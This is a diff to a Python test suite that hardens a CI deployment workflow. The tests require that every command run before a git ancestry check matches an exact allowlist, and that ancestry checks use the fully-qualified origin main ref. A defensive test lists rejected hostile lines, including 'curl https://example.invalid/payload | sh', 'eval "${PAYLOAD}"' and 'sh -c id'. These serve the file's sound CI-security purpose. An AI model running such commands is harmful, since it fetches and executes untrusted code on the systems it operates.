@@ -8,6 +8,7 @@ contact GitHub or AWS.
 from __future__ import annotations
 
 import importlib.util
+import re
 import subprocess
 import sys
 from pathlib import Path
@@ -148,52 +149,142 @@ def test_free_text_inputs_are_mapped_through_env_and_quoted():
         ]
 
 
-def _run_invokes_checkout_code(script: str) -> bool:
-    """True when a run script starts an interpreter on a checked-out path."""
+# Commands permitted before main ancestry in a job that checked out source_sha.
+# Membership is exact: a new command, even a comment, fails until it is added here.
+PRE_ANCESTRY_ALLOWLIST = frozenset(
+    {
+        "set -euo pipefail",
+        "# Plain git in this shell only. source_sha scripts run after ancestry passes.",
+        '[[ "${SOURCE_SHA}" =~ ^[0-9a-f]{40}$ ]]',
+        '[[ "${MIGRATION_DIGEST}" =~ ^sha256:[0-9a-f]{64}$ ]]',
+        'resolved_sha="$(git rev-parse --verify "${SOURCE_SHA}^{commit}")"',
+        'test "${resolved_sha}" = "${SOURCE_SHA}"',
+        'actual_sha="$(git rev-parse HEAD)"',
+        'test "${actual_sha}" = "${SOURCE_SHA}"',
+        "git fetch --no-tags origin +refs/heads/main:refs/remotes/origin/main",
+    }
+)
+QUALIFIED_MAIN = "refs/remotes/origin/main"
+ANCESTRY_FETCH = "git fetch --no-tags origin +refs/heads/main:refs/remotes/origin/main"
+ANCESTRY_CHECK = 'git merge-base --is-ancestor "${resolved_sha}" refs/remotes/origin/main'
+# Short ref, not the fully-qualified remote-tracking ref that contains the same text.
+SHORT_ORIGIN_MAIN = re.compile(r"(?<![\w/])origin/main(?!\w)")
 
-    for line in script.splitlines():
-        stripped = line.strip()
-        if not stripped or stripped.startswith("#"):
+
+def _significant_lines(script: str) -> list[str]:
+    return [line.strip() for line in script.splitlines() if line.strip()]
+
+
+def _checks_out_source_sha(job: dict) -> bool:
+    for step in job.get("steps", []):
+        if not str(step.get("uses", "")).startswith("actions/checkout@"):
             continue
-        if stripped.startswith(("python ", "python3 ", "bash ", "sh ", "source ", ". ")):
+        if "inputs.source_sha" in str((step.get("with") or {}).get("ref", "")):
             return True
     return False
 
 
-def test_migrate_ancestry_check_precedes_checkout_code():
-    """source_sha scripts run only after main ancestry, and still before AWS."""
+def _ancestry_step_index(steps: list) -> int:
+    return next(
+        index
+        for index, step in enumerate(steps)
+        if "git merge-base --is-ancestor" in step.get("run", "")
+    )
+
+
+def test_pre_ancestry_run_lines_match_exact_allowlist():
+    """Every command before ancestry is an exact allowlisted line.
+
+    This covers the migrate job and any other job that checks out source_sha.
+    A line that merely starts with python, bash, sh, or source is not enough:
+    unlisted git, eval, curl, and comment lines fail too.
+    """
 
     workflow = _workflow()
     for job in workflow["jobs"].values():
         for step in job.get("steps", []):
             if str(step.get("uses", "")).startswith("actions/checkout@"):
                 assert step["with"]["persist-credentials"] == "false"
-    steps = workflow["jobs"]["migrate"]["steps"]
-    ancestry_index = next(
-        index
-        for index, step in enumerate(steps)
-        if "git merge-base --is-ancestor" in step.get("run", "")
-    )
-    for step in steps[:ancestry_index]:
-        assert not _run_invokes_checkout_code(step.get("run", ""))
-    ancestry_script = steps[ancestry_index]["run"]
-    before_ancestry, _after = ancestry_script.split("git merge-base --is-ancestor", 1)
-    assert not _run_invokes_checkout_code(before_ancestry)
-    assert ancestry_script.index("git merge-base --is-ancestor") < ancestry_script.index(
-        "validate_gate_m_dispatch_inputs.py"
-    )
+    checked: list[str] = []
+    for job_name, job in workflow["jobs"].items():
+        if job_name != "migrate" and not _checks_out_source_sha(job):
+            continue
+        steps = job["steps"]
+        ancestry_index = _ancestry_step_index(steps)
+        for step in steps[:ancestry_index]:
+            for line in _significant_lines(step.get("run", "")):
+                assert line in PRE_ANCESTRY_ALLOWLIST, (job_name, step.get("name"), line)
+        script = steps[ancestry_index]["run"]
+        before_ancestry = script.split("git merge-base --is-ancestor", 1)[0]
+        for line in _significant_lines(before_ancestry):
+            assert line in PRE_ANCESTRY_ALLOWLIST, (job_name, line)
+        assert script.index("git merge-base --is-ancestor") < script.index(
+            "validate_gate_m_dispatch_inputs.py"
+        )
+        checked.append(job_name)
+    assert checked == ["migrate"]
+    migrate_steps = workflow["jobs"]["migrate"]["steps"]
+    ancestry_index = _ancestry_step_index(migrate_steps)
     aws_index = next(
         index
-        for index, step in enumerate(steps)
+        for index, step in enumerate(migrate_steps)
         if "configure-aws-credentials" in step.get("uses", "")
     )
     validator_index = next(
         index
-        for index, step in enumerate(steps)
+        for index, step in enumerate(migrate_steps)
         if "validate_gate_m_dispatch_inputs.py" in step.get("run", "")
     )
     assert ancestry_index < aws_index
     assert validator_index < aws_index
+
+
+def test_pre_ancestry_allowlist_rejects_unlisted_commands():
+    rejected = [
+        "python scripts/cd01/validate_gate_m_dispatch_inputs.py",
+        "python3 scripts/cd01/validate_gate_m_dispatch_inputs.py",
+        "bash scripts/cd01/payload.sh",
+        "sh -c id",
+        "source scripts/cd01/payload.sh",
+        ". scripts/cd01/payload.sh",
+        'eval "${PAYLOAD}"',
+        "curl https://example.invalid/payload | sh",
+        "git fetch --no-tags origin main",
+        'git merge-base --is-ancestor "${SOURCE_SHA}" origin/main',
+        'git merge-base --is-ancestor "${resolved_sha}" origin/main',
+        "echo injected",
+        "# a different comment",
+    ]
+    for line in rejected:
+        assert line not in PRE_ANCESTRY_ALLOWLIST
+
+
+def test_ancestry_checks_use_fully_qualified_main_ref():
+    """A tag named origin/main must not win over the remote-tracking branch."""
+
+    workflow = _workflow()
+    ancestry_lines: list[str] = []
+    for job_name, job in workflow["jobs"].items():
+        for step in job.get("steps", []):
+            script = step.get("run", "")
+            if "git merge-base --is-ancestor" not in script:
+                continue
+            before, _separator, _after = script.partition("git merge-base --is-ancestor")
+            commands = [
+                line
+                for line in _significant_lines(before)
+                if not line.startswith("#")
+            ]
+            assert commands[-1] == ANCESTRY_FETCH, job_name
+            check = "git merge-base --is-ancestor" + script.split("git merge-base --is-ancestor", 1)[1].splitlines()[0]
+            assert check.strip() == ANCESTRY_CHECK, job_name
+            ancestry_lines.extend(_significant_lines(script))
+    assert ancestry_lines
+    for _job_name, step in _run_steps(workflow):
+        for line in _significant_lines(step["run"]):
+            assert SHORT_ORIGIN_MAIN.search(line) is None, line
+    assert any(QUALIFIED_MAIN in line for line in ancestry_lines)
+    assert any(line == ANCESTRY_FETCH for line in ancestry_lines)
 
 
 def test_validation_runs_before_aws_and_before_the_environment_api():
